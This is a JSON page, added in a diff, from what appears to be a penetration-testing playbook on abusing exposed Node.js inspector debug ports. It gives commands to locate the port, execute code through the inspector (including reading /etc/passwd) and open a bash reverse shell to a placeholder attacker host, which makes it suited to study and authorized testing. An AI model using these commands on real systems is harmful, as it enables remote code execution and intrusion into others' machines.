@@ -1,0 +1,308 @@
+{
+ "slug": "debug-ports",
+ "title": "Debug Ports — Node Inspector & Friends",
+ "navTitle": "",
+ "icon": "🐛",
+ "sector": "network",
+ "group": "network",
+ "groupLabel": "Network Services",
+ "kind": "service",
+ "order": 120,
+ "reviewed": "2026-12-05",
+ "tags": [
+  "debug-ports"
+ ],
+ "description": "a debug port is an open door that the developer left for themselves. When a process starts with `--inspect`, `--debug`, or a similar flag, it usually accepts commands from anyone who can reach the port. These are not a protocol you scan for by name — you find them in a process list, a `netstat` output, or a container config, then talk to them directly.",
+ "intro": [],
+ "sections": [
+  {
+   "id": "debug-ports-detect-a-debug-port",
+   "title": "Detect a debug port",
+   "rawTitle": "Detect a debug port",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "debug-ports-01",
+     "n": "01",
+     "title": "Find the process and the port",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "target",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "ps aux | grep -- --inspect\nps aux | grep -- --debug\nss -tulpn\nnetstat -ano"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a process started with `--inspect`, `--inspect-brk`, `--debug`, or `--debug-brk`, and the port it bound to (9229 is the Node default).",
+      "decision": "bound to `0.0.0.0` or the target's own address → reachable in Step 02. Bound to `127.0.0.1` → you need local access or a tunnel.",
+      "next": "Step 02.",
+      "mistake": "reading only `ps aux` without the full command line. The flag is often at the end of a long `node` invocation.",
+      "evidence": "the process command line and the listening socket."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "node",
+     "tags": [
+      "node"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "debug-ports-anonymous-access",
+   "title": "Anonymous access",
+   "rawTitle": "Anonymous access",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "debug-ports-02",
+     "n": "02",
+     "title": "Reach the inspector endpoint",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS http://<TARGET_IP>:9229/json\ncurl -sS http://<TARGET_IP>:9229/json/list\nnode inspect <TARGET_IP>:9229"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a JSON array with a `webSocketDebuggerUrl`, or `Debugger attached` from the CLI.",
+      "decision": "the JSON responds → Step 03. Connection refused but the port is open → the inspector may speak only WebSocket; use the Node CLI or a DevTools tunnel.",
+      "next": "Step 03.",
+      "mistake": "loading the port in a browser. The inspector protocol is WebSocket, not plain HTTP; the browser shows only the JSON metadata.",
+      "evidence": "the JSON metadata (with the URL) and the attached-debugger message."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "node",
+     "tags": [
+      "node"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "debug-ports-exploit",
+   "title": "Exploit",
+   "rawTitle": "Exploit",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "debug-ports-03",
+     "n": "03",
+     "title": "Execute in the target's context",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "target",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "text",
+       "code": "exec('process.getuid()')\nexec('require(\"child_process\").execSync(\"id\").toString()')\nexec('require(\"child_process\").execSync(\"cat /etc/passwd\").toString()')"
+      },
+      {
+       "lang": "bash",
+       "code": "node inspect <TARGET_IP>:9229"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "the inspector is reachable and `node inspect` has attached.",
+      "lookFor": "the return value of each expression — the UID, the `id` output, or file contents.",
+      "decision": "execution works → the process's own privileges are your privileges. Drop to a shell in Step 04.",
+      "next": "Step 04.",
+      "mistake": "assuming the inspector runs as root. It runs as the process owner; check `process.getuid()` before planning escalation.",
+      "evidence": "the expression and its output, plus the process owner."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "node",
+     "tags": [
+      "node"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "debug-ports-04",
+     "n": "04",
+     "title": "Turn the inspector into a shell",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "target",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "text",
+       "code": "exec('require(\"child_process\").execSync(\"bash -i >& /dev/tcp/<ATTACKER_IP>/<LOCAL_PORT> 0>&1\")')"
+      },
+      {
+       "lang": "bash",
+       "code": "nc -lvnp <LOCAL_PORT>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "code execution through the inspector from Step 03.",
+      "lookFor": "a callback on the listener with the target's hostname and `id`.",
+      "decision": "shell arrives → capture proof and enumerate locally. No callback → outbound egress is filtered; read files through `exec` instead.",
+      "next": "the Linux PrivEsc page.",
+      "mistake": "sending a Bash payload to a process that is not Bash. Confirm the OS and shell first, or read the flag through `exec` and skip the shell.",
+      "evidence": "the callback, `id`, `hostname`, and the process command line that exposed the port."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "node",
+     "tags": [
+      "node"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "debug-ports-decision-tree",
+   "title": "Decision tree",
+   "rawTitle": "Decision tree",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Finding",
+      "Do this",
+      "Do not"
+     ],
+     "rows": [
+      [
+       "`--inspect` in a process list",
+       "Check the bind address (Step 01)",
+       "Assume it is local-only"
+      ],
+      [
+       "Bound to `127.0.0.1`",
+       "Tunnel or get local access",
+       "Try to connect directly"
+      ],
+      [
+       "`/json` responds",
+       "Attach with `node inspect` (Step 02)",
+       "Use a browser as the client"
+      ],
+      [
+       "Execution works",
+       "Read files or spawn a shell (Steps 03-04)",
+       "Assume root"
+      ],
+      [
+       "No egress",
+       "Read data through `exec`",
+       "Fight a filtered reverse shell"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "debug-ports-troubleshooting",
+   "title": "Troubleshooting",
+   "rawTitle": "Troubleshooting",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Symptom",
+      "Cause",
+      "Fix"
+     ],
+     "rows": [
+      [
+       "`Connection refused`",
+       "Bound to loopback only",
+       "Tunnel to the port or run locally"
+      ],
+      [
+       "`WebSocket connection failed`",
+       "Wrong client or URL",
+       "Use `node inspect` or the `ws://` URL from `/json`"
+      ],
+      [
+       "`exec` returns undefined",
+       "Async context",
+       "Use `execSync(...).toString()`"
+      ],
+      [
+       "Inspector closes immediately",
+       "`--inspect-brk` waits for a breakpoint",
+       "Resume or attach a DevTools client"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "debug-ports-evidence",
+   "title": "Evidence",
+   "rawTitle": "Evidence",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "The process command line showing the debug flag and the port.",
+      "The `/json` metadata proving the inspector is open.",
+      "The executed expressions and their output.",
+      "The shell callback and `id`, if one was obtained."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "debug-ports-references",
+   "title": "References",
+   "rawTitle": "References",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "Node.js inspector:",
+      "`node inspect --help`."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "debug-ports-verification-note",
+   "title": "Verification note",
+   "rawTitle": "Verification note",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "The Node.js inspector technique is carried over from the previous `other-services` page and reworded. `node` is installed on the audit host but no inspector was contacted, so every step is **Documented**. Remote bind addresses are environment dependent, and the shell step needs outbound egress."
+    }
+   ],
+   "tables": []
+  }
+ ],
+ "stepCount": 4,
+ "commandCount": 6
+}
